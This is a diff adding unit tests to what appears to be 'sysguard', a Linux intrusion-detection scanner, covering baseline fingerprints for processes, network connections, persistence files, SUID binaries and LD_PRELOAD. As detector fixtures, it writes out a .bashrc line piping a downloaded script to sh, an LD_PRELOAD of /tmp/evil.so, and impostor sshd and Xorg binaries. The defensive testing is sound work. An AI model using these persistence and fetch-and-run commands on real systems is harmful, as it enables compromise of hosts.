@@ -5,6 +5,9 @@ Run with:  python -m unittest discover -s sysguard/tests
 
 from __future__ import annotations
 
+import contextlib
+import io
+import json
 import os
 import socket
 import struct
@@ -12,7 +15,7 @@ import tempfile
 import unittest
 from unittest import mock
 
-from sysguard import detectors, engine, netinfo, procinfo
+from sysguard import baseline, cli, detectors, engine, netinfo, procinfo
 from sysguard.findings import Finding, Severity
 
 
@@ -169,6 +172,289 @@ class LdPreloadTests(unittest.TestCase):
             self.assertNotIn(os.path.join(home, ".profile"), persisted_paths)
 
 
+class BaselineIdentityTests(unittest.TestCase):
+    """What one scan calls "the same finding" as another scan.
+
+    Two different threats must never share an identity: the second one would
+    be taken for the first and not be reported. And the same thing must keep
+    its identity when only volatile details (PIDs, ports) change.
+    """
+
+    def new_findings(self, before, after):
+        base = {
+            "findings": [
+                {"fingerprint": f.fingerprint(), "finding": f.to_dict()} for f in before
+            ]
+        }
+        return baseline.diff_findings(after, base).new
+
+    # --- processes ----------------------------------------------------------
+
+    def suspicious(self, *procs):
+        with mock.patch.object(procinfo, "all_processes", return_value=list(procs)):
+            return detectors.detect_suspicious_processes()
+
+    def test_process_with_the_same_name_elsewhere_is_new(self):
+        a = procinfo.Process(pid=10, comm="helper", exe="/tmp/a/helper", cmdline="helper")
+        b = procinfo.Process(pid=11, comm="helper", exe="/dev/shm/helper", cmdline="helper")
+        new = self.new_findings(self.suspicious(a), self.suspicious(a, b))
+        self.assertEqual([f.evidence["exe"] for f in new], ["/dev/shm/helper"])
+
+    def test_restarted_process_is_not_new(self):
+        a = procinfo.Process(pid=10, comm="helper", exe="/tmp/a/helper", cmdline="helper")
+        again = procinfo.Process(pid=999, comm="helper", exe="/tmp/a/helper", cmdline="helper")
+        self.assertEqual(self.new_findings(self.suspicious(a), self.suspicious(again)), [])
+
+    def test_deleting_the_binary_of_a_running_process_is_new(self):
+        a = procinfo.Process(pid=10, comm="helper", exe="/tmp/a/helper", cmdline="helper")
+        gone = procinfo.Process(pid=10, comm="helper", exe="/tmp/a/helper", cmdline="helper",
+                                exe_deleted=True)
+        self.assertEqual(len(self.new_findings(self.suspicious(a), self.suspicious(gone))), 1)
+
+    def input_readers(self, *procs):
+        with mock.patch.object(procinfo, "all_processes", return_value=list(procs)):
+            return detectors.detect_input_monitors()
+
+    def test_input_reader_with_a_known_name_elsewhere_is_new(self):
+        dev = ["/dev/input/event3"]
+        real = procinfo.Process(pid=5, comm="Xorg", exe="/usr/lib/xorg/Xorg",
+                                cmdline="Xorg", open_paths=dev)
+        fake = procinfo.Process(pid=6, comm="Xorg", exe="/home/u/.cache/Xorg",
+                                cmdline="Xorg", open_paths=dev)
+        new = self.new_findings(self.input_readers(real), self.input_readers(real, fake))
+        self.assertEqual([f.evidence["exe"] for f in new], ["/home/u/.cache/Xorg"])
+
+    def test_another_script_of_the_same_interpreter_is_new(self):
+        dev = ["/dev/input/event3"]
+        py = "/usr/bin/python3.13"
+        pad = procinfo.Process(pid=5, comm="python3", exe=py,
+                               cmdline="python3 /opt/gamepad.py", open_paths=dev)
+        log = procinfo.Process(pid=6, comm="python3", exe=py,
+                               cmdline="python3 /opt/other.py", open_paths=dev)
+        new = self.new_findings(self.input_readers(pad), self.input_readers(pad, log))
+        self.assertEqual([f.evidence["cmdline"] for f in new], ["python3 /opt/other.py"])
+
+    def test_unreadable_executables_are_told_apart_by_command_line(self):
+        dev = ["/dev/input/event3"]
+        a = procinfo.Process(pid=5, comm="daemon", cmdline="daemon --a", open_paths=dev)
+        b = procinfo.Process(pid=6, comm="daemon", cmdline="daemon --b", open_paths=dev)
+        self.assertEqual(len(self.new_findings(self.input_readers(a), self.input_readers(a, b))), 1)
+
+    # --- network --------------------------------------------------------------
+
+    def network(self, conns, procs):
+        owners = {c.inode: pid for c, pid in conns}
+        by_pid = {p.pid: p for p in procs}
+        with mock.patch.object(netinfo, "all_connections", return_value=[c for c, _ in conns]), \
+             mock.patch.object(procinfo, "socket_inode_to_pid", return_value=owners), \
+             mock.patch.object(procinfo, "read_process",
+                               side_effect=lambda pid, **k: by_pid.get(pid)):
+            return detectors.detect_network()
+
+    @staticmethod
+    def conn(inode, state, local=("0.0.0.0", 4444), remote=("203.0.113.9", 443)):
+        c = mock.Mock(spec=["proto", "local_ip", "local_port", "remote_ip", "remote_port",
+                            "state", "inode"])
+        c.proto, c.state, c.inode = "tcp", state, inode
+        c.local_ip, c.local_port = local
+        c.remote_ip, c.remote_port = remote
+        return c
+
+    def test_connection_to_a_known_address_by_another_program_is_new(self):
+        browser = procinfo.Process(pid=20, comm="browser", exe="/usr/bin/browser")
+        spy = procinfo.Process(pid=21, comm="browser", exe="/home/u/.x/browser")
+        one = (self.conn(1, "ESTABLISHED"), 20)
+        two = (self.conn(2, "ESTABLISHED"), 21)
+        new = self.new_findings(self.network([one], [browser]),
+                                self.network([one, two], [browser, spy]))
+        self.assertEqual(len(new), 1)
+
+    def test_reconnecting_from_another_port_and_pid_is_not_new(self):
+        before = procinfo.Process(pid=20, comm="browser", exe="/usr/bin/browser")
+        after = procinfo.Process(pid=77, comm="browser", exe="/usr/bin/browser")
+        a = (self.conn(1, "ESTABLISHED", local=("10.0.0.2", 50000)), 20)
+        b = (self.conn(9, "ESTABLISHED", local=("10.0.0.2", 50777)), 77)
+        self.assertEqual(
+            self.new_findings(self.network([a], [before]), self.network([b], [after])), [])
+
+    def test_port_taken_over_by_another_program_is_new(self):
+        sshd = procinfo.Process(pid=20, comm="sshd", exe="/usr/sbin/sshd")
+        fake = procinfo.Process(pid=21, comm="sshd", exe="/tmp/sshd")
+        self.assertEqual(len(self.new_findings(
+            self.network([(self.conn(1, "LISTEN"), 20)], [sshd]),
+            self.network([(self.conn(1, "LISTEN"), 21)], [fake]))), 1)
+
+    def test_loopback_port_opened_to_the_network_is_new(self):
+        db = procinfo.Process(pid=20, comm="db", exe="/usr/bin/db")
+        self.assertEqual(len(self.new_findings(
+            self.network([(self.conn(1, "LISTEN", local=("127.0.0.1", 5432)), 20)], [db]),
+            self.network([(self.conn(1, "LISTEN", local=("0.0.0.0", 5432)), 20)], [db]))), 1)
+
+    # --- files that make things start by themselves ------------------------------
+
+    def persistence(self, home, crontab=""):
+        out = mock.Mock(returncode=0 if crontab else 1, stdout=crontab)
+        with mock.patch("os.path.expanduser", return_value=home), \
+             mock.patch.object(detectors.subprocess, "run", return_value=out):
+            return detectors.detect_persistence()
+
+    @staticmethod
+    def put(home, name, text):
+        path = os.path.join(home, name)
+        os.makedirs(os.path.dirname(path), exist_ok=True)
+        with open(path, "w") as fh:
+            fh.write(text)
+
+    def test_changed_files_are_new_and_unchanged_ones_are_not(self):
+        cases = {
+            ".config/autostart/app.desktop":
+                ("[Desktop Entry]\nExec=/usr/bin/app\n", "[Desktop Entry]\nExec=/tmp/app\n"),
+            ".config/systemd/user/app.service":
+                ("[Service]\nExecStart=/usr/bin/app\n", "[Service]\nExecStart=/tmp/app\n"),
+            ".bashrc":
+                ("curl http://a.example | sh\n",
+                 "curl http://a.example | sh\ncurl http://b.example | sh\n"),
+        }
+        for name, (old, changed) in cases.items():
+            with self.subTest(file=name), tempfile.TemporaryDirectory() as home:
+                self.put(home, name, old)
+                before = self.persistence(home)
+                self.assertEqual(self.new_findings(before, self.persistence(home)), [])
+                self.put(home, name, changed)
+                self.assertEqual(len(self.new_findings(before, self.persistence(home))), 1)
+
+    def test_job_added_to_an_existing_crontab_is_new(self):
+        with tempfile.TemporaryDirectory() as home:
+            before = self.persistence(home, "0 5 * * * /usr/bin/backup\n")
+            same = self.persistence(home, "0 5 * * * /usr/bin/backup\n")
+            more = self.persistence(home, "0 5 * * * /usr/bin/backup\n* * * * * /opt/x\n")
+        self.assertEqual(self.new_findings(before, same), [])
+        self.assertEqual(len(self.new_findings(before, more)), 1)
+
+    def test_suid_binary_with_the_same_name_in_another_directory_is_new(self):
+        def scan(*dirs):
+            def as_root(path, *a, **k):
+                st = real_lstat(path, *a, **k)
+                return os.stat_result((st.st_mode, st.st_ino, st.st_dev, st.st_nlink, 0,
+                                       st.st_gid, st.st_size, st.st_atime, st.st_mtime,
+                                       st.st_ctime))
+            with mock.patch.object(detectors, "_SUID_SEARCH_DIRS", dirs), \
+                 mock.patch("os.lstat", side_effect=as_root):
+                return detectors.detect_suid()
+
+        real_lstat = os.lstat
+        with tempfile.TemporaryDirectory() as a, tempfile.TemporaryDirectory() as b:
+            for d in (a, b):
+                self.put(d, "tool", "#!/bin/sh\n")
+                os.chmod(os.path.join(d, "tool"), 0o4755)
+            new = self.new_findings(scan(a), scan(a, b))
+            self.assertEqual([f.evidence["path"] for f in new], [os.path.join(b, "tool")])
+
+    def test_persisted_preload_with_another_library_is_new(self):
+        def scan(home):
+            with mock.patch.object(procinfo, "all_processes", return_value=[]), \
+                 mock.patch("os.path.isfile", side_effect=lambda p: p.endswith(".bashrc")), \
+                 mock.patch("glob.glob", return_value=[]), \
+                 mock.patch("os.path.expanduser", return_value=home):
+                return detectors.detect_ld_preload()
+
+        with tempfile.TemporaryDirectory() as home:
+            self.put(home, ".bashrc", "export LD_PRELOAD=/usr/lib/libgood.so\n")
+            before = scan(home)
+            self.assertEqual(self.new_findings(before, scan(home)), [])
+            self.put(home, ".bashrc", "export LD_PRELOAD=/tmp/evil.so\n")
+            self.assertEqual(len(self.new_findings(before, scan(home))), 1)
+
+    def test_identities_do_not_carry_command_lines(self):
+        # They end up in baseline files and reports; a command line can hold a password.
+        dev = ["/dev/input/event3"]
+        p = procinfo.Process(pid=5, comm="python3", exe="/usr/bin/python3",
+                             cmdline="python3 x.py --password=hunter2", open_paths=dev)
+        self.assertNotIn("hunter2", self.input_readers(p)[0].fingerprint())
+
+
+class BaselineFileTests(unittest.TestCase):
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.path = os.path.join(tmp.name, "sub", "baseline.json")
+
+    def scan(self, *findings, root=False):
+        result = engine.ScanResult()
+        result.findings = list(findings)
+        result.ran_as_root = root
+        return result
+
+    def run_cli(self, *argv, result):
+        out, err = io.StringIO(), io.StringIO()
+        with mock.patch.object(cli, "run_scan", return_value=result), \
+             contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            code = cli.main(list(argv))
+        return code, out.getvalue(), err.getvalue()
+
+    def test_round_trip(self):
+        f = Finding("cat", "title", Severity.HIGH, "detail", key="k")
+        baseline.save_baseline(self.scan(f), self.path)
+        diff = baseline.diff_findings([f], baseline.load_baseline(self.path))
+        self.assertEqual((diff.new, diff.resolved, diff.changed), ([], [], []))
+        self.assertEqual(diff.unchanged, [f])
+
+    def test_new_resolved_and_changed(self):
+        old = Finding("c", "old", Severity.HIGH, "d")
+        low = Finding("c", "same", Severity.LOW, "d")
+        high = Finding("c", "same", Severity.HIGH, "d")
+        add = Finding("c", "added", Severity.MEDIUM, "d")
+        baseline.save_baseline(self.scan(old, low), self.path)
+        diff = baseline.diff_findings([high, add], baseline.load_baseline(self.path))
+        self.assertEqual([f.title for f in diff.new], ["added"])
+        self.assertEqual([d["title"] for d in diff.resolved], ["old"])
+        self.assertEqual([(o, f.title) for o, f in diff.changed], [("LOW", "same")])
+        self.assertTrue(diff.has_new_actionable())
+
+    def test_file_of_another_format_version_is_refused(self):
+        # Its identities mean something else: everything would look new.
+        baseline.save_baseline(self.scan(), self.path)
+        with open(self.path) as fh:
+            data = json.load(fh)
+        data["baseline_version"] = 1
+        with open(self.path, "w") as fh:
+            json.dump(data, fh)
+        with self.assertRaises(ValueError):
+            baseline.load_baseline(self.path)
+        code, _, err = self.run_cli("--baseline", self.path, result=self.scan())
+        self.assertEqual(code, 1)
+        self.assertIn("save a new baseline", err)
+
+    def test_malformed_file_is_refused(self):
+        os.makedirs(os.path.dirname(self.path))
+        for text in ("[]", "{}", "not json"):
+            with open(self.path, "w") as fh:
+                fh.write(text)
+            with self.subTest(text=text):
+                code, _, err = self.run_cli("--baseline", self.path, result=self.scan())
+                self.assertEqual(code, 1)
+                self.assertIn("Could not read baseline", err)
+
+    def test_cli_exit_codes(self):
+        f = Finding("c", "t", Severity.HIGH, "d")
+        self.assertEqual(self.run_cli("--save-baseline", self.path, result=self.scan(f))[0], 0)
+        self.assertEqual(self.run_cli("--baseline", self.path, result=self.scan(f))[0], 0)
+        g = Finding("c", "t", Severity.HIGH, "d", key="another one")
+        code, out, _ = self.run_cli("--baseline", self.path, result=self.scan(f, g))
+        self.assertEqual(code, 2)
+        self.assertIn("NEW: 1", out)
+
+    def test_scans_with_different_privileges_are_pointed_out(self):
+        # Without root the owners of sockets are not visible, so they do not match.
+        baseline.save_baseline(self.scan(root=True), self.path)
+        _, out, _ = self.run_cli("--baseline", self.path, result=self.scan(root=False))
+        self.assertIn("root", out)
+        _, out, _ = self.run_cli("--baseline", self.path, "--json", result=self.scan(root=False))
+        self.assertTrue(json.loads(out)["privilege_mismatch"])
+        _, out, _ = self.run_cli("--baseline", self.path, "--json", result=self.scan(root=True))
+        self.assertFalse(json.loads(out)["privilege_mismatch"])
+
+
 class EngineTests(unittest.TestCase):
     def test_run_scan_aggregates_and_times(self):
         result = engine.run_scan()
@@ -187,6 +473,39 @@ class EngineTests(unittest.TestCase):
         result = engine.run_scan(["network"])
         # Should not raise and should produce a well-formed result.
         self.assertIsInstance(result.sorted_findings(), list)
+
+
+class GuiHelperTests(unittest.TestCase):
+    """The GUI's row-normalisation helpers (no Tk display required)."""
+
+    def test_row_from_finding_carries_fields_and_status(self):
+        from sysguard import gui
+        f = Finding("net", "Listening port 22/tcp", Severity.LOW, "detail",
+                    {"port": 22}, "close it")
+        row = gui._row_from_finding(f, "NEW")
+        self.assertEqual(row.status, "NEW")
+        self.assertEqual(row.severity, "LOW")
+        self.assertEqual(row.category, "net")
+        self.assertEqual(row.title, "Listening port 22/tcp")
+        self.assertEqual(row.evidence, {"port": 22})
+
+    def test_row_from_finding_defaults_to_no_status(self):
+        from sysguard import gui
+        f = Finding("c", "t", Severity.INFO, "d")
+        self.assertEqual(gui._row_from_finding(f).status, "")
+
+    def test_row_from_dict_tolerates_missing_keys(self):
+        from sysguard import gui
+        row = gui._row_from_dict({"severity": "HIGH", "title": "gone"}, "RESOLVED")
+        self.assertEqual(row.status, "RESOLVED")
+        self.assertEqual(row.severity, "HIGH")
+        self.assertEqual(row.title, "gone")
+        self.assertEqual(row.remediation, "")   # defaulted
+        self.assertEqual(row.evidence, {})       # defaulted
+
+    def test_fmt_time_handles_zero(self):
+        from sysguard import gui
+        self.assertEqual(gui._fmt_time(0), "unknown time")
 
 
 if __name__ == "__main__":
